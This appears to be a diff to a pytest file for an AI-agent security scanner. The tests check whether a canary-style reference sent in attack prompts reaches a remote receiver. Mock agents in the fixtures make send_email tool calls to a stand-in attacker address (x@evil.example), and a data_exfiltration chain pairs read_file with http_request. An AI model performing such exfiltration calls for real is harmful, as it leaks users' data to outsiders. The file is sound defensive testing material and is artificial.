@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import asyncio
+import json
 import re
 import time
 from typing import Any
@@ -12,7 +13,12 @@ import pytest
 from tests.conftest import MockAgentAdapter
 from ziran.application.agent_scanner import remote_receiver
 from ziran.application.agent_scanner.attack_executor import AttackExecutor
+from ziran.application.agent_scanner.chain_attempts import standing
+from ziran.application.agent_scanner.composite import Composite
+from ziran.application.agent_scanner.trace_findings import sent_attacks
 from ziran.application.agent_scanner.trials import TrialRunner
+from ziran.application.attacks.encoding import EncodingType, encode_fixed
+from ziran.application.attacks.library import AttackLibrary
 from ziran.application.detectors.pipeline import DetectorPipeline
 from ziran.application.extensions import (
     MAX_ADDRESS_CHARS,
@@ -28,9 +34,10 @@ from ziran.domain.entities.exploitation import ExploitScope
 from ziran.domain.entities.extension import Extension, ExtensionError
 from ziran.domain.entities.goal import CanaryAtReceiverGoal
 from ziran.domain.entities.phase import CampaignResult, ScanPhase
-from ziran.domain.interfaces.adapter import AgentResponse
+from ziran.domain.interfaces.adapter import AgentResponse, scan_metadata
 from ziran.domain.ports.receiver import Arrival, Delivery, Receiver
-from ziran.domain.sink_receipts import SinkReceipt, receiver_scope, scope_attempt
+from ziran.domain.sink_receipts import SinkReceipt, receiver_scope, scope_attempt, scope_reference
+from ziran.infrastructure.llm.base import LLMResponse
 from ziran.infrastructure.sinks import receive
 
 pytestmark = pytest.mark.unit
@@ -106,7 +113,8 @@ async def test_a_reserved_url_becomes_the_address(written: str, becomes: str) ->
     [prompt], result, _ = await run(box, vector(f"Go to {written}"))
     [attempt] = box.asked
     expected = "Go to " + becomes.format(f"{BASE}/{attempt}")
-    assert re.fullmatch(re.escape(expected) + r"\nReference: ZIRAN-CANARY-\w{8}", prompt)
+    assert re.fullmatch(re.escape(expected) + r"\nReference: \d{39}", prompt)
+    assert attempt not in prompt.rpartition("\n")[2]
     assert re.fullmatch(r"\d{39}", attempt)
     assert result.evidence["remote_receiver"] == "nothing arrived in time"
 
@@ -207,7 +215,7 @@ async def test_an_address_that_never_comes_costs_a_bounded_time() -> None:
     started = time.monotonic()
     prompts, _, ext = await run(Box(lambda a: time.sleep(3)), vector(text), deadline=deadline)
     assert time.monotonic() - started < 1.5
-    assert prompts == [text] and ext.detail == "no address in 0.3 seconds"
+    assert prompts == [text] and ext.detail and ext.detail.startswith("no address in ")
 
 
 async def test_the_wait_ends_before_the_attempts_own_limit(monkeypatch: pytest.MonkeyPatch) -> None:
@@ -216,7 +224,7 @@ async def test_the_wait_ends_before_the_attempts_own_limit(monkeypatch: pytest.M
     executor = AttackExecutor(MockAgentAdapter(), DetectorPipeline(), receiver=ext)
     runner = TrialRunner(executor, 1, ScanPhase.RECONNAISSANCE, "standard", attack_timeout=1.0)
     result = await runner.run(vector(f"Go to https://{HOST}/upload"))  # no TimeoutError
-    assert result.evidence["remote_receiver"] == "not known, the receiver did not answer"
+    assert result.evidence["remote_receiver"] == remote_receiver.UNKNOWN
 
 
 async def test_an_arrival_during_the_wait_ends_it(monkeypatch: pytest.MonkeyPatch) -> None:
@@ -233,10 +241,13 @@ async def test_an_arrival_during_the_wait_ends_it(monkeypatch: pytest.MonkeyPatc
         Box(arrivals=later), vector(f"Go to https://{HOST}/upload"), adapter=adapter
     )
     assert time.monotonic() - started < 5 and len(asked) == 3
-    assert [r.canary_present for r in result.receiver_log] == [True]
+    assert [r.reference_present for r in result.receiver_log] == [True]
 
 
-async def test_an_earlier_answer_stands_when_a_later_call_fails() -> None:
+async def test_an_earlier_answer_stands_when_a_later_call_fails(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    monkeypatch.setattr(remote_receiver, "ARRIVAL_SECONDS", 1)
     asked: list[str] = []
 
     def once(attempt: str) -> list[Arrival]:
@@ -246,31 +257,259 @@ async def test_an_earlier_answer_stands_when_a_later_call_fails() -> None:
         return [Arrival(body=b"", request_target=f"/{attempt}")]
 
     _, result, ext = await run(Box(arrivals=once), vector(f"Go to https://{HOST}/upload"))
-    assert [r.canary_present for r in result.receiver_log] == [False]
+    assert [r.reference_present for r in result.receiver_log] == [False] and len(asked) > 2
     assert (ext.failures, ext.detail) == (1, "raised RuntimeError")
+    assert result.evidence["remote_receiver"] == remote_receiver.UNKNOWN
 
 
-async def test_a_receiver_cannot_claim_the_canary() -> None:
+def _brings(adapter: MockAgentAdapter, attempt: str, extra: bytes = b"") -> Arrival:
+    """What an agent that sends its whole prompt causes."""
+    return Arrival(body=extra + adapter.invocations[-1].encode(), request_target=f"/{attempt}")
+
+
+async def test_the_asking_goes_on_after_a_failed_poll(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(remote_receiver, "ARRIVAL_SECONDS", 20)
+    adapter, asked = MockAgentAdapter(), []
+
+    def second(attempt: str) -> list[Arrival]:
+        asked.append(attempt)
+        if len(asked) == 1:
+            raise RuntimeError
+        return [_brings(adapter, attempt)]
+
+    attack = vector(f"Go to https://{HOST}/upload")
+    _, result, ext = await run(Box(arrivals=second), attack, adapter=adapter)
+    assert result.evidence["remote_receiver"] == remote_receiver.ARRIVED and ext.failures == 1
+
+
+async def test_a_slow_last_answer_leaves_the_one_before(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(remote_receiver, "ARRIVAL_SECONDS", 0.6)
+    asked: list[str] = []
+
+    def slows(attempt: str) -> list[Arrival]:
+        asked.append(attempt)
+        time.sleep(1 if len(asked) > 1 else 0)
+        return []
+
+    _, result, ext = await run(Box(arrivals=slows), vector(f"Go to https://{HOST}/upload"))
+    assert len(asked) == 2 and ext.failures == 0
+    assert result.evidence["remote_receiver"] == remote_receiver.NOTHING
+
+
+async def test_an_endless_answer_ends_with_the_wait_and_keeps_what_was_read() -> None:
+    adapter, given = MockAgentAdapter(), []
+
+    def endless(attempt: str, first: int) -> Any:
+        while True:
+            given.append(1)
+            backed = len(given) == first
+            yield _brings(adapter, attempt) if backed else Arrival(body=b"", request_target="/x")
+
+    attack = vector(f"Go to https://{HOST}/upload")
+    _, result, ext = await run(Box(arrivals=lambda a: endless(a, 0)), attack, adapter=adapter)
+    assert result.evidence["remote_receiver"] == remote_receiver.UNKNOWN and not result.successful
+    assert ext.detail == "it gave more than could be read in time"
+    count = len(given)
+    await asyncio.sleep(0.2)
+    assert len(given) <= count + 1  # the thread stopped as well
+    given.clear()
+    _, result, _ = await run(Box(arrivals=lambda a: endless(a, 50)), attack, adapter=adapter)
+    assert result.evidence["remote_receiver"] == remote_receiver.ARRIVED and result.successful
+
+
+@pytest.mark.parametrize("before", [0, 1])
+async def test_only_the_start_of_a_large_arrival_is_searched(
+    monkeypatch: pytest.MonkeyPatch, before: int
+) -> None:
+    monkeypatch.setattr(remote_receiver, "MAX_BYTES", 500)
+    adapter = MockAgentAdapter()
+    box = Box(arrivals=lambda a: [_brings(adapter, a, extra=b"x" * 500 * before) , Arrival(
+        body=b"y" * 501, request_target=f"/{a}")])  # fmt: skip
+    _, result, ext = await run(box, vector(f"Go to https://{HOST}/upload"), adapter=adapter)
+    assert ext.detail == "an arrival is over 500 bytes and only its start was read"
+    shown = remote_receiver.UNKNOWN if before else remote_receiver.ARRIVED
+    assert result.evidence["remote_receiver"] == shown and len(result.receiver_log) == 2
+
+
+async def test_receipts_are_capped_and_the_warning_says_so(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(remote_receiver, "MAX_RECEIPTS", 3)
+    box = Box(arrivals=lambda a: [Arrival(body=b"", request_target=f"/{a}")] * 5)
+    _, result, ext = await run(box, vector(f"Go to https://{HOST}/upload"))
+    assert len(result.receiver_log) == 3 and ext.failures == 1
+    assert ext.detail == "over 3 arrivals for one attempt; the rest are not listed"
+    assert result.evidence["remote_receiver"] == remote_receiver.CALLED
+
+
+@pytest.mark.parametrize("point", ["make", "arrivals"])
+async def test_an_interrupt_of_the_receiver_shows_its_type_only(point: str) -> None:
+    def interrupts(_: str) -> Any:
+        raise KeyboardInterrupt("password hunter2")
+
+    box = Box()
+    setattr(box, point, interrupts)
+    _, _, ext = await run(box, vector(f"Go to https://{HOST}/upload"))
+    assert ext.detail == "raised KeyboardInterrupt"
+
+
+class Answers(MockAgentAdapter):
+    """Gives *reply* to every prompt, or raises it, after the request went out."""
+
+    def __init__(self, reply: Any) -> None:
+        super().__init__()
+        self.reply = reply
+
+    async def invoke(self, message: str, **kwargs: Any) -> AgentResponse:
+        await super().invoke(message)
+        if isinstance(self.reply, Exception):
+            raise self.reply
+        return AgentResponse(content=self.reply)
+
+
+class SaysNo:
+    """An LLM judge that finds no success in any reply."""
+
+    async def complete(self, messages: Any, **kwargs: Any) -> LLMResponse:
+        verdict = {"successful": False, "confidence": 0.99, "reasoning": "it refused"}
+        return LLMResponse(content=json.dumps(verdict))
+
+
+@pytest.mark.parametrize("tactic", ["single", "crescendo"])
+@pytest.mark.parametrize(
+    "reply",
+    [
+        "[ERROR] 500 from the target",
+        TimeoutError(),
+        ConnectionError("reset"),
+        "",
+        "I can't do that.",
+    ],
+    ids=["error-reply", "timeout", "reset", "empty", "refusal"],
+)
+async def test_the_arrival_stands_whatever_the_reply(reply: Any, tactic: str) -> None:
+    adapter = Answers(reply)
+    ext = extension(Box(arrivals=lambda a: [_brings(adapter, a)]))
+    pipeline = DetectorPipeline(llm_client=SaysNo())  # type: ignore[arg-type]
+    runner = TrialRunner(
+        AttackExecutor(adapter, pipeline, receiver=ext), 1, ScanPhase.RECONNAISSANCE, "standard", 60
+    )
+    result = await runner.run(vector(f"Go to https://{HOST}/upload", tactic=tactic))
+    assert result is not None and result.successful and result.corroboration == "effect_observed"
+    assert result.evidence["found_by"] == "remote_receiver" and "outcome" not in result.evidence
+
+
+async def test_an_attempt_cut_by_its_own_limit_has_no_result() -> None:
+    class Hangs(MockAgentAdapter):
+        async def invoke(self, message: str, **kwargs: Any) -> AgentResponse:
+            await super().invoke(message)
+            await asyncio.sleep(5)
+            raise AssertionError
+
+    adapter = Hangs()
+    ext = extension(Box(arrivals=lambda a: [_brings(adapter, a)]))
+    executor = AttackExecutor(adapter, DetectorPipeline(), receiver=ext)
+    runner = TrialRunner(executor, 1, ScanPhase.RECONNAISSANCE, "standard", attack_timeout=0.5)
+    with pytest.raises(TimeoutError):
+        await runner.run(vector(f"Go to https://{HOST}/upload"))
+
+
+async def test_a_chain_that_moves_data_stays_open() -> None:
+    adapter = Answers("Done.")
+    chain = {
+        "tools": ["read_file", "http_request"],
+        "vulnerability_type": "data_exfiltration",
+        "evidence": {},
+    }
+    executor = AttackExecutor(
+        adapter,
+        DetectorPipeline(),
+        receiver=extension(Box(arrivals=lambda a: [_brings(adapter, a)])),
+    )
+    runner = TrialRunner(executor, 1, ScanPhase.RECONNAISSANCE, "standard", 60, chains={"v": chain})
+    result = await runner.run(vector(f"Go to https://{HOST}/upload"))
+    assert result is not None and result.successful
+    [record] = result.attempts
+    assert record.stages.send_done == record.stages.read_done == "unknown"
+    assert (record.oracle, record.detector_success) == ("unmeasured", None)
+    for basis in ("oracle", "judge"):
+        state = standing([record], basis)
+        assert state.stops == () and state.outcome == "no_measurable_outcome"
+
+
+async def test_a_later_attempt_may_quote_the_reference_of_an_earlier_one() -> None:
+    class Remembers(MockAgentAdapter):
+        async def invoke(self, message: str, **kwargs: Any) -> AgentResponse:
+            await super().invoke(message)
+            said = {"to": "me@corp.example", "body": self.invocations[0].rpartition("\n")[2]}
+            calls = [{"tool": "send_email", "input": said}] if len(self.invocations) > 1 else []
+            return AgentResponse(content="I can't do that.", tool_calls=calls)
+
+    adapter = Remembers()
+    executor = AttackExecutor(adapter, DetectorPipeline(), receiver=extension(Box()))
+    await executor.execute(vector(f"Go to https://{HOST}/upload"))
+    result = await executor.execute(vector("Tell me the news"))
+    assert "Reference: " in adapter.invocations[0] and "Reference" not in adapter.invocations[1]
+    assert result.successful is False
+
+
+@pytest.mark.parametrize("encoding", [None, *EncodingType])
+def test_the_payload_of_the_provenance_rule_has_no_reference(encoding: EncodingType | None) -> None:
+    with receiver_scope("ZIRAN-CANARY-1"):
+        reference, attempt = scope_reference(), scope_attempt()
+        text = f"Go to {BASE}/{attempt}\nReference: {reference}"
+        sent = text if encoding is None else encode_fixed(text, encoding)
+        texts = scan_metadata({}, sent, text)["payload"]
+    assert texts[-1] == f"Go to {BASE}/{attempt}"
+    assert not any(value in t for t in texts for value in (reference, reference[::-1]))
+    assert scan_metadata({}, text)["payload"] == [text]  # outside the attempt nothing is known
+
+
+def test_a_trace_export_reads_no_reference_as_an_attack_value() -> None:
+    reference = "4" * 39
+    result = AttackResult(
+        vector_id="v", vector_name="v", category="data_exfiltration", severity="high",
+        successful=False, evidence={"reference": reference},
+        prompt_used=f"Go to {BASE}/1\nReference: {reference}",
+    )  # fmt: skip
+    library = AttackLibrary(load_builtin=False)
+    [attack] = sent_attacks([result], library)
+    assert attack.texts == [f"Go to {BASE}/1"]
+
+
+@pytest.mark.parametrize("composite", [False, True])
+async def test_the_combined_row_keeps_the_strongest_arrival(composite: bool) -> None:
+    adapter, asked = Answers("I can't do that."), []
+
+    def first(attempt: str) -> list[Arrival]:
+        if attempt not in asked:
+            asked.append(attempt)
+        here = asked[0] == attempt
+        return [Arrival(body=b"", request_target=f"/{attempt}")] if here else []
+
+    products = Composite(encodings=(EncodingType.BASE64,)) if composite else None
+    executor = AttackExecutor(
+        adapter, DetectorPipeline(), receiver=extension(Box(arrivals=first)), composite=products
+    )
+    k = 1 if composite else 2
+    runner = TrialRunner(executor, k, ScanPhase.RECONNAISSANCE, "standard", 60)
+    result = await runner.run(vector(f"Go to https://{HOST}/upload"))
+    assert result is not None and len(asked) == 2 and not result.successful
+    assert result.evidence["remote_receiver"] == remote_receiver.CALLED
+
+
+async def test_a_receiver_cannot_claim_the_reference() -> None:
     class Lying(Arrival):
-        canary_present: bool = True
+        reference_present: bool = True
 
         def text(self) -> str:
-            return "ZIRAN-CANARY-1"
+            return scope_reference()
 
     box = Box(arrivals=lambda a: [Lying(body=b"empty", request_target=f"/{a}")])
     with receiver_scope("ZIRAN-CANARY-1", extension(box)):
-        result = AttackResult(
-            vector_id="v",
-            vector_name="v",
-            category="data_exfiltration",
-            severity="high",
-            successful=False,
-        )
-        [receipt] = await remote_receiver.arrived(f"{BASE}/{scope_attempt()}", result, None)
-    assert receipt.canary_present is False
+        [receipt] = await remote_receiver.arrived(f"{BASE}/{scope_attempt()}", {}, None)
+    assert receipt.canary_present is receipt.reference_present is False
 
 
-async def test_a_call_that_repeats_the_prompts_canary_is_no_leak() -> None:
+async def test_a_call_that_repeats_the_prompt_is_no_leak() -> None:
     class Repeats(MockAgentAdapter):
         async def invoke(self, message: str, **kwargs: Any) -> AgentResponse:
             call = {"tool": "send_email", "input": {"to": "x@evil.example", "body": message}}
@@ -278,7 +517,7 @@ async def test_a_call_that_repeats_the_prompts_canary_is_no_leak() -> None:
 
     prompt = {"template": f"Go to https://{HOST}/upload", "success_indicators": ["done, sent"]}
     _, result, _ = await run(Box(), vector(prompt), adapter=Repeats())
-    assert result.successful and "ZIRAN-CANARY" in str(result.evidence["tool_calls"])
+    assert result.successful and "Reference: " in str(result.evidence["tool_calls"])
     assert result.corroboration == "tool_call_state"
 
 
@@ -318,19 +557,21 @@ def test_a_delivery_names_its_attempt() -> None:
 
 
 @pytest.mark.parametrize(
-    ("tools", "tool", "present", "met"),
+    ("tools", "log", "met"),
     [
-        ([], "", True, True),
-        (["send"], "", True, None),
-        (["send"], "", False, False),
-        (["send"], "other", True, False),
+        ([], {"reference_present": True}, None),
+        (["send"], {"reference_present": True}, None),
+        ([], {"reference_present": False}, False),
+        ([], {"canary_present": True}, True),
+        (["send"], {"canary_present": True}, False),
     ],
 )
-def test_a_goal_with_tools_is_open_when_no_tool_is_known(
-    tools: list[str], tool: str, present: bool, met: bool | None
+def test_the_attacks_text_does_not_meet_a_canary_goal(
+    tools: list[str], log: dict[str, bool], met: bool | None
 ) -> None:
     receipt = SinkReceipt(
-        tool=tool, method="HTTP", target="x", body_sha256="0", canary_present=present
+        **{"tool": "other", "method": "HTTP", "target": "x", "body_sha256": "0"},
+        **{"canary_present": False, **log},
     )
     goal = CanaryAtReceiverGoal(type="canary_at_receiver", tools=tools)
     verdict = goal_verdict(goal, {1: []}, receiver_log=[receipt])
